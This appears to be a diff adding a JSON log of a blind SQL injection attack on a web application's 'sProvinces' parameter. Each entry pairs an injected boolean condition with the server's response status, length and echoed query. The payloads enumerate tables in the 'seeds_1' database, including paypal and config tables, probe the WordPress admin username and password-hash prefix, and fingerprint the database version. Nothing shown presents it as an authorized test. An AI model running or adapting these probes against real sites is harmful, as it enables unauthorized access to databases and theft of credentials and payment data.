@@ -1,0 +1,71 @@
+{
+ "slice": "N",
+ "res": {
+  "tbl_config": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%config%')>0 AND '1",
+   "s": 200,
+   "len": 97239,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  },
+  "tbl_paypal": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%paypal%')>0 AND '1",
+   "s": 200,
+   "len": 23699,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  },
+  "tbl_site": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE 'site%')>0 AND '1",
+   "s": 200,
+   "len": 23696,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  },
+  "tbl_setting": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE '%setting%')>0 AND '1",
+   "s": 200,
+   "len": 23700,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  },
+  "wpuser_bob": {
+   "cond": "(SELECT user_login FROM seeds_1.wp_users WHERE ID=1)='bob",
+   "s": 200,
+   "len": 143,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT user_login FROM seeds_1.wp_user"
+  },
+  "wphash": {
+   "cond": "(SELECT user_pass FROM seeds_1.wp_users WHERE ID=1) LIKE '$P$B%",
+   "s": 200,
+   "len": 149,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT user_pass FROM seeds_1.wp_users"
+  },
+  "ntab300": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1')>300 AND '1",
+   "s": 200,
+   "len": 23670,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  },
+  "ver10": {
+   "cond": "(SELECT @@version) LIKE '10.%",
+   "s": 200,
+   "len": 97151,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT @@version) LIKE '10.%\",\"raOut\":["
+  },
+  "ver11": {
+   "cond": "(SELECT @@version) LIKE '11%",
+   "s": 200,
+   "len": 23610,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT @@version) LIKE '11%\",\"raOut\":[{"
+  },
+  "ver555": {
+   "cond": "(SELECT @@version) LIKE '5.5.5%",
+   "s": 200,
+   "len": 23613,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT @@version) LIKE '5.5.5%\",\"raOut\""
+  },
+  "tbl_sl": {
+   "cond": "(SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds_1' AND table_name LIKE 'sl\\_%')>20 AND '1",
+   "s": 200,
+   "len": 97238,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema"
+  }
+ }
+}
